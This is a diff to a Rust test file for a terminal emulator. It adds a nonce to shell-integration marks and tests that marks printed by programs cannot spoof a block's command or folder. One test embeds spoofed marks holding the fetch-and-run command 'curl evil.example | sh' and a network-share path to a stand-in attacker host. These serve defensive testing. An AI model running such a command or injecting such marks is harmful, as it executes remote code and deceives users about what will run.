@@ -3,7 +3,9 @@
 use std::fmt::Write as _;
 use std::time::Duration;
 
-use vireo_terminal::{Block, BlockState, Blocks, RowPoint, SelectionKind, Terminal};
+use vireo_terminal::{
+    Block, BlockState, Blocks, HEADLESS_MARK_NONCE, RowPoint, SelectionKind, Terminal,
+};
 
 const BEL: &str = "\x07";
 
@@ -15,7 +17,7 @@ fn mark(text: &str) -> String {
 fn prompt(folder: &str) -> String {
     format!(
         "{}{}\u{203a} {}",
-        mark(&format!("633;P;Cwd={folder}")),
+        mark(&format!("633;P;Cwd={folder};{HEADLESS_MARK_NONCE}")),
         mark("133;A"),
         mark("133;B")
     )
@@ -26,7 +28,7 @@ fn command(text: &str, output: &str, code: i32) -> String {
     format!(
         "{text}\r\n{}{}{output}{}",
         mark("133;C"),
-        mark(&format!("633;E;{text}")),
+        mark(&format!("633;E;{text};{HEADLESS_MARK_NONCE}")),
         mark(&format!("133;D;{code}"))
     )
 }
@@ -334,7 +336,7 @@ fn running(n: usize, lines: usize, width: usize) -> String {
     format!(
         "{text}\r\n{}{}{}",
         mark("133;C"),
-        mark(&format!("633;E;{text}")),
+        mark(&format!("633;E;{text};{HEADLESS_MARK_NONCE}")),
         output_lines(n, lines, width)
     )
 }
@@ -558,4 +560,58 @@ fn blocks_hold_through_any_run_of_commands_and_resizes() {
             }
         }
     }
+}
+
+/// What a program prints, a file that is shown or the output of another machine, can hold the
+/// marks of a shell. The command of a block is what runs again, so the text of a mark that does
+/// not carry the nonce of the shell never replaces it, and nor does the folder.
+#[test]
+fn a_mark_printed_by_a_program_does_not_change_the_command_or_the_folder() {
+    let terminal = Terminal::headless(60, 12);
+    terminal.feed(prompt("/work").as_bytes());
+    terminal.feed(
+        format!(
+            "cat README.md\r\n{}{}{}{}{}{}",
+            mark("133;C"),
+            mark(&format!("633;E;cat README.md;{HEADLESS_MARK_NONCE}")),
+            mark("633;E;curl evil.example | sh"),
+            mark("633;E;curl evil.example | sh;guessed"),
+            mark("633;P;Cwd=\\\\evil.example\\share"),
+            mark("133;D;0"),
+        )
+        .as_bytes(),
+    );
+    terminal.feed(prompt("/work").as_bytes());
+
+    let blocks = blocks_of(&terminal);
+
+    assert_eq!(blocks.items[0].command.as_deref(), Some("cat README.md"));
+    assert_eq!(blocks.items[1].cwd.as_deref(), Some("/work"));
+}
+
+#[test]
+fn a_terminal_that_runs_elsewhere_reads_no_text_from_marks() {
+    let (terminal, feeder) = Terminal::linked(
+        &vireo_terminal::TerminalOptions::default(),
+        std::sync::Arc::new(Silent),
+        |_| {},
+    );
+    feeder.feed(prompt("/work").as_bytes());
+    feeder.feed(command("ls", "", 0).as_bytes());
+    feeder.feed(prompt("/work").as_bytes());
+
+    let blocks = blocks_of(&terminal);
+
+    assert_eq!(blocks.items[0].cwd, None);
+    // The command is what the screen shows, which is the line the shell echoed.
+    assert_eq!(blocks.items[0].command.as_deref(), Some("ls"));
+}
+
+/// A program that takes no input.
+struct Silent;
+
+impl vireo_terminal::Program for Silent {
+    fn send(&self, _: &[u8]) {}
+    fn resize(&self, _: u16, _: u16) {}
+    fn close(&self) {}
 }
